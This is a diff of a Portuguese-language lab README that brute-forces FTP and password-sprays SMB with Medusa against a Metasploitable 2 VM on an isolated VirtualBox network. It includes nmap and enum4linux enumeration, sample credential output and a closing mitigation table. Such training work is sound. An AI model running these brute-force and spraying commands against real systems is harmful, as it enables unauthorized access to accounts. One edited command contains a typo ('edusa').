@@ -7,7 +7,7 @@ Projeto prático de cibersegurança com Kali Linux, Medusa e Metasploitable 2 (V
 >
 ---
 ## 1. Configuração do Ambiente (VirtualBox)
-| VM                   | Função                                    | Interface de Rede                | Exemplo de IP   |
+| VM                   | Função                                    | Interface de Rede                |  IP   |
 | :------------------- | :---------------------------------------- | :------------------------------- | :-------------- |
 | **Kali Linux**       | Atacante (`medusa`, `nmap`, `enum4linux`) | *Host-Only Adapter* (`vboxnet0`) | `192.168.56.102` |
 | **Metasploitable 2** | Alvo (FTP, DVWA e SMB)                    | *Host-Only Adapter* (`vboxnet0`) | `192.168.56.103` |
@@ -15,15 +15,13 @@ Projeto prático de cibersegurança com Kali Linux, Medusa e Metasploitable 2 (V
 ### Passos no VirtualBox
 1. Acesse **Ferramentas → Rede → Redes Exclusivas de Hospedeiro (Host-Only)** e confirme a sub-rede `192.168.56.0/24`.
 2. Em **ambas as VMs**, configure o **Adaptador 1** como **Placa em modo exclusivo de hospedeiro (Host-Only)**.
-3. Valide a conectividade a partir do Kali Linux:
-Vá em Ferramentas → Rede → Redes Exclusivas de Hospedeiro (Host-Only) e confirme a rede 192.168.56.0/24 (com DHCP ativo ou IP estático).
-Nas configurações de ambas as VMs, defina o Adaptador 1 como Placa em modo exclusivo de hospedeiro (Host-Only).
+3. Valide a conectividade a partir do Kali Linux/Metasploitable2:
 
 ```bash
 ifconfig
 ```
 
-#### Resultado Kalinux
+#### Resultado Kali Linux
 
 <img width="1732" height="630" alt="image" src="https://github.com/user-attachments/assets/4e10ba98-ce84-439a-aa1f-a07913397601" />
 
@@ -32,7 +30,7 @@ ifconfig
 <img width="721" height="317" alt="image" src="https://github.com/user-attachments/assets/88b5aa32-f981-4485-adfb-d30de81b8eb7" />
 
 ---
-## 2 Criando Wordlists
+## 2. Criando Wordlists
 ```bash
 echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
 ```
@@ -49,7 +47,8 @@ medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ftp -t 6
 ```bash
 ftp 192.168.56.103
 ```
-*(Usuário:mfsadmin e Senha:mfsadmin)*
+msfadmin (*(Usuário: msfadmin e Senha: msfadmin)*)
+
 <img width="1360" height="747" alt="image" src="https://github.com/user-attachments/assets/c0cace68-2ee9-4efa-bde0-cad80460183d" />
 
 ---
@@ -87,6 +86,7 @@ nmap -sV 192.168.56.103
 <img width="937" height="630" alt="image" src="https://github.com/user-attachments/assets/96d09124-ce67-4fbd-87a1-63c5dae5b2f0" />
 
 Portas alvos identificadas: 21/ftp (vsFTPd 2.3.4), 80/http (Apache), 139/445 (Samba smbd).
+
 ### Enumeração inicial com `enum4linux`
 
 ```bash
@@ -126,28 +126,22 @@ echo -e "123456\nmsfadmin\nWelcome123\npassword" > senhas_spray.txt
 
 A maioria são contas internas de sistema/serviço (bin, daemon, sys, www-data, sshd, postfix, etc.). Para o laboratório, vale priorizar as contas com RID alto (criadas para uso/aplicação, acima de 0xbb8 = 3000) e algumas contas administrativas/de serviço:
 
-msfadmin (rid:[0xbb8]) — conta padrão do Metasploitable 2
-user (rid:[0xbba]) — conta de usuário comum
-service (rid:[0xbbc]) — conta de serviço
-root, postgres, ftp (relevantes dependendo do serviço testado)
-
 ### Execução do *Password Spraying* no SMB
 
 
 
 ```bash
-medusa -h 192.168.56.103 \
-  -U wordlists/smb_users.txt \
-  -p "msfadmin" \
-  -M smbnt -t 2
+edusa -h 192.168.56.103 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50  
 ```
 <img width="902" height="742" alt="image" src="https://github.com/user-attachments/assets/f405a697-e891-4179-97f8-feba9d08a672" />
- senha 
+**Credencial encontrada:**
+```text
 2026-12-20 01:46:24 ACCOUNT FOUND: [smbnt] Host: 192.168.56.103 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
- validação
+ ```
+**Validação de acesso:**
  <img width="816" height="452" alt="image" src="https://github.com/user-attachments/assets/9be20af1-7ba6-488a-a1b0-04237404bb50" />
-
-Recomendações de Mitigação
+---
+## 6.Recomendações de Mitigação
 
 | Serviço / Vetor                      | Medidas de Defesa Recomendadas                                                                                                                                                                                      |
 | :----------------------------------- | :------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
